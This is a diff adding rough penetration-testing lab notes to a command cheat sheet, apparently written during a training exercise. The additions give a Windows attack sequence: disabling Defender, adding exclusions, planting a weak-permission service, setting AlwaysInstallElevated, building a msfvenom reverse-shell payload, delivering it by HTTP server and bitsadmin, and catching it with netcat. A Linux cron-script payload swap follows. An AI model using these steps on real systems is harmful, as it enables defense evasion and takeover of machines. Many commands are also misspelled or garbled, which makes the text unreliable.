@@ -290,6 +290,62 @@ enum4linux -U ip
 nmap -p 111 2049 ip -sV
 showmount -e ip
 --script=nfs_show-mount
+```
+```bash
+c:/windows/system32>wmic
+Set-MpPreference -DisableRealtimeMonitoring $true
+mkdir "c:\programe\files\vulservice" 
+echo@echo off> "c:\pograme file\vuln service\legit.bat
+se.exe creat vuln sve binpath="c:/programe file\vuln service\legit.exe" start=auto
+icacls "c:/programe files \vuln service" /grant "everyone:(01)(CI)F"
+run as admin_______________
+reg add HKLM\software\policies\microsoft\windows\installer \v AlwayasInstallElevaled /t REG-DOWNLOAD /d 1 /f 
+msfvenom -p windows/x64/shell -reverse_tcp LHOST-ip LPORT=4445 -f exe -o payload.exe
+ptyhon3 -m http.server 8080
+terminal 2
+nc -lvnp 4445
+in win 10
+net user student1 password123 /add
+net localgroup user student1 /add
+open browser download payload and run
+wmic afe list bnef
+in kali
+wmic afe list bnef
+in win 10
+wmic service lists brief
+wmic product get name,version
+wmic process list brief
+wmic os get caption,version,buildnumber
+wmic service getname,pathname,statemode | findir /i "auto"
+icaelc "c:/programe Files/vulnservice" 
+reg queary HULKM\software\policies\microsoft\windows\installer /v AlwayesInstallElvated 
+Add-mappreFerence Exclusionpath "c:/users/public"
+Add-mapperfetures /ExclutionExtantion
+net-mapperfetures /select_object:ExclusionExtansion"
+BITSADMIN  
+in kali 
+bitsadmin /transfer my_job /download /prority FORGROUND http://ip:8080/payload.exe c:/user/public/playground.exe
+copy c:/userx/public/playground.exe
+new terminal 
+nc -lnvp 4445
+previous terminal 
+wmic service where name="valnsve" start service
+wmic process callcreat c:/programefiles/vulnservice/legit.exe
+windows/system32 cd .. cd ..
+##LINUX PREVELIAGE ESCALATION
+vim /usr/local/bin/cleanup.sh
+#!/bin/bash
+echo "$(date): cleanup script started ">>/tmp/cleanup.log
+find /tmp -name ".log" -mtime+7_delete 2>/dev/null
+echo "$(date): cleanup complete ">>/tmp/cleanup.log
+wq
+chmod +x /usr/local/bin/cleanup.sh
+crontab -e 
+***** /user/local/bin/cleanup.sh 
+ctrl+s ctrls x
+crontab -l
+remove  the bash file add payload
+eco"#!bin/bash">
 
 ```
 
